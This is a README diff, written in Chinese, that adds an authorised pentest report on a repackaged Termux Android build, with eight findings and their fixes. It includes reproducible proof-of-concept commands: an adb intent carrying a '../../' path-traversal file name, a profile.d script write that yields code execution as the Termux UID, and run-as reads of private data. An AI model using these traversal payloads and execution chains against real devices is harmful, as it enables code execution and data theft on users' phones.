@@ -1120,33 +1120,170 @@ MCP 调用示例：
 
 ## Android 渗透测试成果
 
-以下为使用 Badger 对 **Termux 定制重打包构建（`com.termux`）** 进行的授权客户端安全测试。测试在 Android 模拟器上完成，使用 Badger 的 ADB/MCP、APK 静态审计，以及系统 `content`、`am`、`uiautomator` 命令验证；仅列出有命令输出或截图佐证的 4 项，未形成结论的检查项不在此展开。
+以下为使用 Badger 对 **Termux 定制重打包构建（`com.termux`）** 进行的授权客户端安全测试。目标为 Android 15 模拟器（`SM-A5360`，`127.0.0.1:7555`）上的 `com.termux` 0.118.3（versionCode 1002，minSdk 24 / targetSdk 28）。测试使用 Badger 的 ADB/MCP、jadx 反编译、APK 清单审计，以及系统 `am`、`content`、`run-as`、`uiautomator` 命令；下列 8 项均注明验证方式，服务端类测试不适用。
 
-> 目标为定制重打包构建；除特别说明外，结论不直接等同于上游 Termux 官方发布版。
+> 目标为定制重打包构建，v2 签名证书为 `CN=APK Signer, OU=Earth, O=Earth`，不是 Termux 官方/F-Droid 证书；结论不直接等同于上游 Termux 官方发布版。
 
-### 已确认问题
+### 结论摘要
 
-| 严重性 | 问题 | 影响 |
-|---|---|---|
-| 严重 | 文件接收 Activity 未校验共享文件名，路径穿越导致任意文件写入并 RCE | `com.termux.filepicker.TermuxFileReceiverActivity` 直接把外部 Provider 的 `_display_name` 当作保存路径；构造 `../../usr/etc/profile.d/...` 可写入 Termux 前缀目录。Termux 下次启动登录 shell 时执行该脚本，代码以 Termux UID 运行。 |
-| 高危 | 导出组件零点击执行 `termux-url-opener` 并向用户脚本注入攻击者参数 | 外部 Intent 可触发用户配置的 URL opener，传入参数未净化，导致脚本注入或命令执行。 |
-| 高危 | 定制重打包构建开启 `debuggable` 并声明多项系统级权限 | 调试面暴露，构建完整性与供应链风险增大；可被重新打包或调试利用。 |
-| 中危 | 文件 Provider 仅依赖运行时 `dangerous` 权限与单行软策略 | `com.termux.files`（`TermuxOpenReceiver$ContentProvider`）授权后缺少第二道访问控制；Provider 暴露 home 与 `/sdcard` 路径。 |
+| ID | 严重性 | 问题 | 验证方式 |
+|---|---|---|---|
+| V1 | 严重 | `TermuxFileReceiverActivity` 路径穿越 → 任意文件写入 | 动态实测 |
+| V2 | 严重 | V1 写入 `$PREFIX/etc/profile.d/*.sh` → Termux UID 命令执行 | 动态实测（端到端） |
+| V3 | 高 | `debuggable=true` → `run-as` 读取私有数据 | 动态实测 |
+| V4 | 高（供应链） | 非官方 v2 签名重打包 | 静态核实 |
+| V5 | 低 | `SettingsActivity` 导出且无权限 | 清单核实 |
+| V6 | 低 | 动态广播未校验来源 | 代码核实 |
+| V7 | 中（默认不可利用） | `RunCommandService` 导出 + dangerous 权限 + 策略门 | 动态实测（默认阻断） |
+| V8 | 信息 | `TermuxDocumentsProvider` 路径未规范化 | 代码核实 |
+
+### V1 路径穿越 → 任意文件写入
+
+**组件**：`com.termux/.filepicker.TermuxFileReceiverActivity`，导出且未声明 `android:permission`。`targetSdk=28` 使带 `SEND`/`VIEW` intent-filter 的组件默认导出，第三方应用可直接拉起。
+
+**根因**：`handleContentUri()` 直接使用 Provider 返回的 `_display_name` 作为文件名；TEXT 分支把 `EXTRA_TITLE`/`EXTRA_SUBJECT` 拼上 `.txt` 后同样直接使用。`saveStreamWithName()` 只用 `new File(receiveDir, attachmentFileName)` 拼接，没有 `getCanonicalPath()`、前缀校验或 `..` 过滤：
+
+```java
+File receiveDir = new File(TERMUX_RECEIVEDIR);          // ~/downloads
+File outFile = new File(receiveDir, attachmentFileName); // 未规范化
+FileOutputStream f = new FileOutputStream(outFile);
+```
+
+**复现**（TEXT 分支）：
+
+```bash
+adb shell am start -W \
+  -n com.termux/com.termux.filepicker.TermuxFileReceiverActivity \
+  -a android.intent.action.SEND -t text/plain \
+  --es android.intent.extra.TEXT 'BADGER_TRAVERSAL_POC' \
+  --es android.intent.extra.TITLE '../../poc-badger-traversal.txt'
+```
+
+保存对话框显示 `../../poc-badger-traversal.txt.txt`；点击 `EDIT` 后落盘到：
+
+```text
+/data/data/com.termux/files/poc-badger-traversal.txt.txt
+```
+
+内容为 `BADGER_TRAVERSAL_POC`，长度 20 字节。STREAM 分支使用恶意 Provider 返回 `_display_name=../../usr/etc/profile.d/zz-badger-poc.sh`，同样可写入 `$PREFIX/etc/profile.d/`。
+
+**影响**：可覆盖或新建 Termux 沙箱内任意可写文件，包括 shell 配置、`$PREFIX` 脚本、`~/bin`、`~/.termux/*`；一次点击即可完成写入。
+
+**修复**：写入前 `getCanonicalFile()` 并校验路径必须位于 `downloads` 前缀内；拒绝 `/`、`\`、`..`；非必要将组件设为 `exported="false"`，确需分享时加签名权限并只接受 `content://` 流。
+
+### V2 任意文件写入 → Termux 上下文命令执行
+
+**链条**：第三方应用 → 导出接收器 → 路径穿越写 `$PREFIX/etc/profile.d/zz-badger-poc.sh` → 用户下次打开 Termux 或新建会话 → 登录 shell 源入 `profile.d/*.sh` → 攻击者脚本以 Termux UID 执行。
+
+**根因**：`files/usr/etc/profile` 会遍历并源入 `etc/profile.d/*.sh`；`TermuxSession` 以 login shell 启动。写入的脚本为：
+
+```bash
+id > /data/data/com.termux/files/home/badger-rce-proof.txt
+echo BADGER_RCE >> /data/data/com.termux/files/home/badger-rce-proof.txt
+```
+
+**复现**：用恶意 Provider 触发 STREAM 分支，保存对话框显示 `../../usr/etc/profile.d/zz-badger-poc.sh`；点击 `EDIT` 后文件为 132 字节。`am force-stop com.termux` 再启动 Termux，证明文件出现，内容为：
+
+```text
+uid=10060(u0_a60) gid=10060(u0_a60) groups=10060(u0_a60),3003(inet),9997(everybody),20060(u0_a60_cache),50060(all_a60)
+BADGER_RCE
+```
+
+**影响**：以 Termux 应用身份执行任意代码，可读取后续放入 Termux 的 SSH 私钥、云 token、shell 历史，并可借 `profile.d` 持久化。该身份持有已授权的存储、通知和网络权限。
+
+**另一条即时执行链**：`TermuxFileReceiverActivity` 在点击 `EDIT` 后若 `$HOME/bin/termux-file-editor` 存在，会通过 `ACTION_SERVICE_EXECUTE` 立即执行。本机该文件不存在，未复现；若用户已配置编辑器，同一次点击即可触发。
+
+**修复**：同 V1；并将 `profile.d`、`$PREFIX/etc` 放在接收器不可写的路径之外，或在写入前强制目标必须位于 `downloads`。
+
+### V3 debuggable → 私有数据读取
+
+**根因**：manifest 中 `android:debuggable="true"`，运行时 `pkgFlags=[ DEBUGGABLE ... ]`。`run-as com.termux` 可直接进入应用 UID 并读取私有目录。
+
+**复现**：
+
+```bash
+adb shell run-as com.termux id -u          # 10060
+adb shell run-as com.termux id -Z          # u:r:runas_app:s0:...
+adb shell run-as com.termux cat shared_prefs/com.termux_preferences.xml
+adb shell dumpsys package com.termux | grep -E 'versionName|flags=\['
+```
+
+`shared_prefs/com.termux_preferences.xml` 可读，`current_session` 为本地终端会话 UUID（截图中已打码），另有 `log_level` 等配置。当前 prefs 没有凭据，但同一机制会覆盖后续 SSH 密钥、shell 历史等文件。
+
+**影响**：任何获得 adb 授权的主机可读取全部私有数据并以应用 UID 执行代码；与 V2 组合可无 UI 持久化。
+
+**修复**：release 构建关闭 `debuggable`；移除 `sharedUserId`；敏感数据不明文存储。
+
+### V4 非官方证书重打包（供应链）
+
+静态审计记录：
+
+```text
+apksigner verify --print-certs base.apk
+Verifies
+Verified using v2 scheme (APK Signature Scheme v2): true
+Signer #1 certificate DN: CN=APK Signer, OU=Earth, O=Earth
+```
+
+仅 v2 签名（v1/v3 均 false），证书为通用自签名 DN，不是 Termux 官方/F-Droid 证书。结合 `debuggable=true`、`sharedUserId=com.termux`、`targetSdk=28`，判定为自建/重打包构建。
+
+> 工具聚合报告曾标记“未发现 APK 签名”，与 `apksigner` 实测不符；该包有 v2 签名，问题在证书来源不可信。
+
+**影响**：若经非可信渠道分发，攻击者可替换任意代码且不影响安装（同签名可升级），并借 `sharedUserId` 继承历史数据。
+
+**修复**：仅分发官方签名构建；校验证书指纹与发布渠道一致。
+
+### V5 SettingsActivity 导出无权限（低）
+
+`com.termux.app.activities.SettingsActivity` 在 manifest 中 `android:exported="true"` 且无 `android:permission`：
+
+```bash
+adb shell am start -W -n com.termux/.app.activities.SettingsActivity
+```
+
+可正常拉起。影响限于展示或切换设置，未发现越权写入路径。建议改为 `exported="false"`。
+
+### V6 动态广播未校验来源（低）
+
+`TermuxActivity` 注册 `com.termux.app.reload_style`、`com.termux.app.request_storage_permissions` 时未传 `broadcastPermission`，action 为全局字符串。任意应用可触发 UI 重载或权限请求提示。建议使用应用内 action 或签名权限。
+
+### V7 RunCommandService（中，默认不可利用）
+
+manifest 中 `RunCommandService` 导出，声明 `android:permission="com.termux.permission.RUN_COMMAND"`（dangerous，安装期授予），action 为 `com.termux.RUN_COMMAND`。服务在 `onStartCommand` 中先检查 `PluginUtils.checkIfAllowExternalAppsPolicyIsViolated()`，要求 `~/.termux/termux.properties` 的 `allow-external-apps=true`；默认值为 false。
+
+**实测**：默认配置下 `am start-foreground-service ...` 返回：
+
+```text
+RunCommandService requires `allow-external-apps` property to be set to `true` in `~/.termux/termux.properties` file.
+```
+
+将属性改为 true 后，同一命令可执行脚本，说明策略门是唯一阻断点。测试结束后已恢复默认注释状态。结论：默认配置不可利用；开启该属性后，持有 `RUN_COMMAND` 权限的应用可执行任意命令（文档化设计）。
+
+### V8 TermuxDocumentsProvider 路径未规范化（信息）
+
+`TermuxDocumentsProvider.getFileForDocId()` 直接 `new File(docId)`，没有 canonical 校验；但 provider 声明 `android.permission.MANAGE_DOCUMENTS`（系统级），第三方应用不可达，当前不构成可利用漏洞。建议仍补 canonical 校验作为纵深防御。
+
+### 服务端类测试项：不适用
+
+Termux 是纯本地终端，没有 HTTP API、没有内置 sshd、没有监听端口。运行时检查未发现 uid 10060 的监听套接字，`files/usr/etc/ssh` 与 `files/home/.ssh` 均不存在。弱口令、任意用户登录、JWT/token 接管、注册/重置、SQLi、任意文件上传、个人信息接口泄露等服务端测试项均不适用；`current_session` 是本地终端会话 UUID，不是认证令牌。
+
+设备上 27042(Frida)、8000、44397、5555 等端口属于 uid 0 或其他组件，与 `com.termux` 无关，未纳入本目标结论。
 
 ### 证据截图
 
-![Termux 测试问题列表与严重性](docs/screenshots/android-pentest-01-findings.png)
+![V1 路径穿越写入对话框](docs/screenshots/android-pentest-01-traversal.png)
 
-![文件接收 Activity 路径穿越 POC](docs/screenshots/android-pentest-02-rce-poc.png)
+![V2 写入 profile.d 后以 Termux UID 执行](docs/screenshots/android-pentest-02-rce.png)
 
-![Badger 中的 Termux 会话与 MCP 调用记录](docs/screenshots/android-pentest-03-workflow.png)
+![V3 debuggable、run-as 与 v2 签名](docs/screenshots/android-pentest-03-debuggable.png)
 
-### 修复建议
+### 修复优先级
 
-- **文件接收 Activity**：不要用外部 `_display_name` 拼接保存路径；只接受 `content://` 流并写入固定私有目录，对文件名做规范化并拒绝 `..`、绝对路径与路径分隔符，同时校验调用方与 URI 权限。
-- **导出组件**：非必要组件设置 `android:exported="false"`；必须导出的组件使用 signature 权限并严格校验 Intent/URI；`termux-url-opener` 对参数做白名单与转义。
-- **构建配置**：发布包关闭 `debuggable`，移除不必要的系统级权限，增加签名/完整性校验并固定构建来源。
-- **文件 Provider**：在 `openFile`/`query` 中做 canonical path 校验与目录白名单，不要仅依赖运行时 `dangerous` 权限；遵循最小权限原则。
+1. **P0**：`TermuxFileReceiverActivity` 写入前做 `getCanonicalPath()` + `downloads` 前缀校验，拒绝 `..`/分隔符；非必要设 `exported="false"`。
+2. **P0**：release 关闭 `debuggable`，移除 `sharedUserId=com.termux`。
+3. **P1**：`profile.d`/`$PREFIX/etc` 增加写入来源校验；`termux-file-editor` 调用前校验文件归属与路径。
+4. **P2**：收敛 `SettingsActivity` 导出；动态广播改应用内 action；`RunCommandService` 保持默认策略关闭。
+5. **P3**：Provider 路径 canonical 校验；native 开启 stack protector；`targetSdk` 升级到 34+ 并显式声明 `android:exported`。
 
 ## 内置 Hook 脚本
 
